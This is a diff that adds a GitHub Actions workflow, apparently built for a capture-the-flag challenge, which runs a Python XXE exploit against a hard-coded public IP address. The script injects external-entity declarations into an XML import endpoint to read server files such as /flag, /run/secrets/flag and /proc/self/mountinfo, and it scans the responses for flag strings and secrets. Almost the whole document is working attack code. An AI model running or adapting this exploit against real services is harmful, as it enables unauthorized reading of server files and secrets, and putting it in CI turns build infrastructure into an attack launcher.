@@ -1,0 +1,48 @@
+name: Meridian CTF Stage27 bounded local-resource probe
+on:
+  push:
+    paths:
+      - '.github/workflows/meridian-stage27.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  file-hints:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: Controlled XXE file-existence hints on approved CTF service
+        run: |
+          python3 - <<'PY'
+          import json,re,time,urllib.request,urllib.error
+          BASE="http://89.108.127.99:8097"
+          DTD=b'<!DOCTYPE m:ClearingEnvelope SYSTEM "file:///app/private/clearing.dtd">'
+          FLAG=re.compile(rb'CTF365\{[^}\r\n]{1,250}\}')
+          def send(path,body=None):
+              req=urllib.request.Request(BASE+path,data=body,headers={'User-Agent':'Meridian-Stage27-CTF/1.0',**({'Content-Type':'application/xml'} if body is not None else {})})
+              try:
+                  with urllib.request.urlopen(req,timeout=18) as z:code,raw=z.status,z.read(130000)
+              except urllib.error.HTTPError as z:code,raw=z.code,z.read(130000)
+              flag=FLAG.search(raw)
+              if flag:print('REAL_FLAG_FOUND',flag.group(0).decode('utf-8','replace'),flush=True)
+              try:obj=json.loads(raw)
+              except ValueError:obj={}
+              return code,obj,raw
+          code,_,xml=send('/api/documents/CLR-2610-071.xml')
+          if code!=200 or DTD not in xml or b'&footer;' not in xml:
+              print('Cannot get fresh expected source',code);raise SystemExit(2)
+          paths=['/app/private/integration-catalog.xml','/flag','/app/flag','/app/private/flag','/run/secrets/flag','/app/private/authorization-register','/proc/self/mountinfo']
+          for path in paths:
+              time.sleep(13)
+              directive=b'<!DOCTYPE m:ClearingEnvelope SYSTEM "file:///app/private/clearing.dtd" [<!ENTITY probe SYSTEM "file://'+path.encode()+b'">]>'
+              payload=xml.replace(DTD,directive,1).replace(b'&footer;',b'&probe;',1)
+              status,obj,raw=send('/api/imports/preview',payload)
+              narr=obj.get('narrative','')
+              text=narr if isinstance(narr,str) else ''
+              print('PATH',path,'HTTP',status,'len',len(text),'nonempty',bool(text.strip()),'detail',str(obj.get('detail',''))[:100],flush=True)
+              if path=='/proc/self/mountinfo' and text:
+                  hints=[w for w in ('flag','secret','auth','app','volume') if w in text.lower()]
+                  print('MOUNTINFO_KEYWORDS',hints,flush=True)
+              if status==429 or FLAG.search(raw):
+                  print('Stopped',status);break
+          PY
